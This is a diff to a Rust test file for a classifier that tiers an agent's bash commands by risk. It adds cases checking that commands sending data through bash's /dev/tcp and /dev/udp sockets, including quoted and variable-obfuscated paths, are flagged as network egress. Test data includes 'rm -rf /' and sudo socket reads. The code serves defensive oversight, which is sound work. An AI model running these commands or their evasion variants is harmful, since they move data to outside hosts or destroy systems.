@@ -95,11 +95,31 @@ fn the_trigger_names_the_path_that_matched() {
         ("cat </dev/udp/h/53 >/dev/tcp/h/80", TRIGGER_UDP),
         ("cat f > /dev/t*/h/80", TRIGGER_EITHER),
         ("cat f > /dev/$p/h/80", TRIGGER_EITHER),
+        // #2936: a quoted path that comes first wins over a plain one after it.
+        ("cat <'/dev/u'dp/h/53 >/dev/tcp/h/80", TRIGGER_UDP),
+        ("cat </dev/tcp/h/80 >'/dev/u'dp/h/53", TRIGGER_TCP),
+        ("cat >/dev/$p/h/1 </dev/udp/h/53", TRIGGER_UDP),
     ];
     for (cmd, want) in cases {
         let input = serde_json::json!({ "command": cmd });
         let (tier, trigger) = classify_with_trigger("bash", Some(&input));
         assert_eq!(tier, RiskTier::NetworkEgress, "{cmd}");
         assert_eq!(trigger.as_deref(), Some(want), "{cmd}");
+    }
+}
+
+/// #2936: a line already at or above `NetworkEgress` keeps its own tier and
+/// trigger; the socket floor is not consulted.
+#[test]
+fn a_higher_tier_keeps_its_own_trigger() {
+    use crate::hitl::tool_tier::{RiskTier, classify_with_trigger};
+    for cmd in ["sudo cat </dev/tcp/h/80", "rm -rf / >/dev/udp/h/53"] {
+        let input = serde_json::json!({ "command": cmd });
+        let (tier, trigger) = classify_with_trigger("bash", Some(&input));
+        assert!(tier > RiskTier::NetworkEgress, "{cmd}: {tier:?}");
+        assert!(
+            !trigger.as_deref().is_some_and(|t| t.starts_with("/dev/")),
+            "{cmd}: {trigger:?}"
+        );
     }
 }
